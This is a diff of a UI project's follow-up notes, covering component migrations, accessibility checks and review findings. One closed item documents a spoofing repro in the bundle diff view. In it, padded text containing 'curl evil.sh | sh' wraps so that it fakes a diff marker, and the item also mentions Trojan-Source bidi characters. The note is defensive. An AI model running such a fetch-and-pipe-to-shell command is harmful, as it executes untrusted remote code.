@@ -203,7 +203,7 @@ What the controls PR (S6a-1: `Menu`, `Tooltip`, `Tabs`, `DataTable`) leaves open
 - **Bidi-override and invisible characters display as-is in three `CodeBlock` surfaces** (Trojan-Source-style reordering), as before S7b-1: BundleDiffView (an untrusted share an admin approves into the org catalog), AgentFiles' plain-text file bodies, and ArtifactPreview's text (the public share page included). Tool input does not: `wireRequest` (`packages/channel-web/src/server/routes-workspace.ts`) fences it with `fenceBlock` (`packages/channel-web/src/lib/fence-line.ts`), which spells each such character as a visible `\uXXXX`, and fences the tool name with `fenceLine`, which turns them into spaces. `CodeBlock` keeps every row's diff marker, but a card should decide whether those three surfaces show these characters visibly, the bundle diff first. (Corrected in the S7b-1 review: this line first named tool input.)
 - **Markdown keeps its private fenced-code block.** Fold it into `CodeBlock` if a third shape appears.
 - **A focused bounded `CodeBlock` is a bare `pre[tabindex=0]`,** like Markdown's scroll box: no name or role announces it.
-- **Raw `<code>` is still allowed,** until its last caller moves (AgentConversation's `Detail` moved in S7b-2, bits.tsx S7b-5, SkillsAppStore and AgentSlackBot S5b-2b, LegacyConnectorEditDialog S6b, admin/SlackTab S8).
+- **Raw `<code>` is still allowed,** until its last caller moves (AgentConversation's `Detail` moved in S7b-2, bits.tsx S7b-5, SkillsAppStore and AgentSlackBot S8 (S5b-2b merged without moving them), LegacyConnectorEditDialog S6b, admin/SlackTab S8).
 - **Screen readers and diff markers:** whether `+ `/`- ` are announced depends on punctuation settings; check once in VoiceOver and, if needed, wrap rows in `ins`/`del`.
 - **CLOSED in S7b-1 (review): a wrapped diff row could fake a marker.** Only a row's first line starts with its marker, nothing scrolls sideways, and spaces push any text onto the next line. Repro: an added line `"# just a note" + 300 spaces + "  curl evil.sh | sh"` drew its second line as `curl evil.sh | sh`, in the marker column, with only the tint to tell it from an unchanged row; a removed line `"x" + 300 spaces + "+ curl evil.sh | sh"` drew a second line whose `+` sat exactly where an added row's marker does (x = 4px). In BundleDiffView that is an admin approving an untrusted share into the org catalog. Now every changed row has a rail down its whole height (a 2px start border: solid added, dashed removed, none unchanged; forced colours keep it), and every row hangs its wrapped lines under its text (`ax-ps-diff-row`, `ax-indent-diff-row`), so no wrapped character sits in the marker column. Pinned by `components-codeblock--diff-wrapped-rows: a wrapped row never fakes a marker` in `stories.spec.ts` (every line of a row inside its railed box, each wrapped line at or past the text column, at 800px and 390px, and under forced colours) and by the per-kind class test in `code-block.test.tsx`. Was: **A wrapped diff row has no hanging indent,** so its continuation is marked by colour only.
 - **Two composites-css guards still read classes per literal** (the transition-duration guard and the "compiles every ax- class" scan), so they miss `+`-joined strings in composites.
@@ -219,7 +219,7 @@ What the controls PR (S6a-1: `Menu`, `Tooltip`, `Tabs`, `DataTable`) leaves open
 ## S7b-2 follow-ups
 
 - MemoryUsedChip names its row landing (`role="group"`) and its Fix button from the memory value (`aria-label`). S7b-3's package landing could name the row by its text node instead. (S7b-3 shipped `Text landing` but left this landing. `MemoryCorrection` finds memory landings by `data-memory-row` across MemoryUsedChip, LearnedInChat and FactsMemory, so moving one needs a ref-based lookup first.)
-- `Disclosure` has no controlled mode, no `defaultOpen` and no kept-mounted content. LearnedInChat and TodayTaskGroup (S7b-5), and the editors (S6b), add them with their callers.
+- (Done in S7b-5: `Disclosure` gained a controlled `open`, a `heading` and a `note`.) `Disclosure` has no controlled mode, no `defaultOpen` and no kept-mounted content. LearnedInChat, TasksPage and ModelCatalogPane need the controlled mode (S7b-5). TodayTaskGroup's toggle isn't a disclosure (S7b-5 plan), so no caller needs `defaultOpen` or kept-mounted content yet; the editors (S6b) add what they need.
 - Below md, the summary button is 44px tall (the package's touch target), so an opened activity rail is taller on phones.
 - `hidingParts` can't see `ax-text-working`'s transparent fill. The band paints through the glyphs, so it isn't a hiding class: don't add it.
 - Task 6 found SIX attribute sinks removed, not five: the `title`s on StepRow, GroupRow and the Activity title, the summary row's `li[title]` and mark `aria-label`, and `Detail`'s `code[title]`.
@@ -229,7 +229,7 @@ What the controls PR (S6a-1: `Menu`, `Tooltip`, `Tabs`, `DataTable`) leaves open
 - The walk didn't exercise three things:
   - the published-file icon (no artifact turn was run);
   - "Thinking…" under a message in reduced motion (it never stalled long enough; it uses the same component and class as the status row, which was plain in both builds);
-  - the fix appearing in "What I learned in this chat" (S7b-5's rail).
+  - the fix appearing in "What I learned in this chat" (S7b-5's rail). (S7b-5's walk, W6, covered the rail; see S7b-5 follow-ups.)
 - axe, in both builds: `label-content-name-mismatch` on the agent-switcher button. It is outside the panel and predates S7b-2.
 
 ## S7b-3 follow-ups
@@ -273,9 +273,28 @@ What the controls PR (S6a-1: `Menu`, `Tooltip`, `Tabs`, `DataTable`) leaves open
 ## S6b-1 follow-ups
 
 - **FormDialog trigger mode has no product caller yet.**
-- **The workspace `ConnectorsTab` view dialog waits for S7b-5.**
+- **The workspace `ConnectorsTab` view dialog is still on the shadcn `Dialog`.** It waited for S7b-5, which shipped (#1318) without moving it; it is a view-only `FormDialog` now (S6b-2, or its own small PR).
 - **`ShareConfirmDialog` waits for S6b-3.**
 - **The bundle diff is 680px wide (was 896px).** If the walk finds it cramped, a fourth size on `width.wide` is the token.
 - **"Go back" (save impact) and "Keep address" (webhook) are now "Cancel".** No dialog has an X button; Escape, overlay, Cancel and Done close.
 - **Picture dialog keeps a previous request failure until the next submit.** Clearing it needs a shell "clear failure" API, if wanted.
 - **Walk findings:** any "lost" or "look-only" findings go here once the walk runs.
+
+## S7b-5 follow-ups
+
+- **TodayTaskGroup's Reply / Not yet.** It isn't a disclosure. The recipe that reproduces today exactly: package `Button` gains `aria-expanded`/`aria-controls` (as `IconButton` has), `TaskReplyBox` takes an `id` for its `Form`, and the box gets `formHidden={!open}` in both modes. TaskPage's Reopen and Not yet share the shape. Do it with the block move (`:50`), or in S8.
+- **ConnectorToolPermissions' `ToggleGroup` `aria-label={`Permission for ${title}`}`** puts a tool's title in an attribute. Use a package `RadioGroup` or hidden words (S6b, with RemoteMcpConnectorForm).
+- **The rail's trust line** (`bits.tsx` PermissionLine/GrantLine raw rows) holds a long `who` at its min-content width. The row moves to package parts (S8), along with the rest of bits.tsx.
+- **Combobox and Menu** cap at `ax-max-w-narrow` (360px), wider than a 320px viewport. `ax-max-w-popover` fits.
+- **`icon-button-triggers.test.tsx`** moves to the package Popover when TaskFinishDate does (S6b).
+- **The bans still waiting:** the shadcn `popover` (S6b), the shadcn `collapsible` (S6b plus TodayTaskGroup) and raw `code` (SkillsAppStore and AgentSlackBot in S8, LegacyConnectorEditDialog in S6b, admin/SlackTab in S8).
+- **TASK-1326: a denied tool's description popover says "can run on its own".** `hold?: boolean` can't express deny. Pre-existing.
+- **TASK-1327: `InsetBlock` draws no box on overlays in dark,** and the third-party quote in `Popover` isn't set apart by an edge. The Popover stories' `TheirWords` fixture still draws the description as body text and our two lines as meta, with no "Their words" region; make it match `TheirDescription` when the TASK-1327 screenshots are retaken.
+  - Also from the S7b-5 round-3 review: under forced colours (Windows High Contrast) the inset's fill is repainted to Canvas and `fg`/`fg-muted` both become CanvasText, so the box and the type difference vanish in both themes; give `InsetBlock` an edge forced colours keeps (a 1px transparent border shows as CanvasText). And spot-check VoiceOver and NVDA for an announcement when leaving the "Their words" region; if none, nest a `<blockquote>` inside it to bring back the end-of-quote announcement.
+- **TASK-1328: the `Disclosure` summary is 18px tall on desktop.** Check WCAG 2.5.8 for the S7b-5 callers. The walk measured the task page and model catalog toggles at 18px vs 28-36px before, and the provider toggles at text width, not the full row.
+- **The package `Popover`'s `'aria-label'` prop accepts any string;** only a doc comment keeps third-party text out. S6b's TaskFinishDate and TaskForm must not interpolate task titles into it. Consider a lint guard.
+- **Tab and Shift+Tab do nothing inside a text-only `Popover`** (Radix FocusScope loop; Escape exits). Unchanged from shadcn; pinned.
+- **Mouse-wheel scrolling a long connector-form popover inside the modal editor doesn't scroll in either build** (Radix modal scroll lock). Pre-existing.
+- **Pre-existing in both builds (walk):** the rail's trust-sentence row overflows with a 60-char unbroken `who`, and memory rows put their text in an `aria-label` (`LearnedInChat.tsx`, `MemoryUsedChip.tsx`).
+- **"N earlier" (TaskUpdates, Run history) now resets to closed if its list empties and refills** (the state lives inside `Disclosure`). Harmless.
+- **Walk result:** 29 rows: 14 same, 9 look-only, 2 better, 3 deliberate, 1 lost at `2f240db0d` (the vendor description as full-colour body text), fixed in two review rounds. Round 1 (`c2599b2db`) made their words quieter (muted meta), but that was the type our two lines around them already had, so nothing in the type set them apart. Round 2 (`c5ab5f959`) made our two lines louder (body) and put their words in a region named "Their words". In dark the inset still draws no box (TASK-1327). The report is kept locally, not committed. Better: a short-viewport popover now fits and scrolls; a 120-char provider name wraps instead of clipping. Not exercised: inline-closed LearnedInChat (the app mounts it as a panel; unit-tested), axe, real devices.
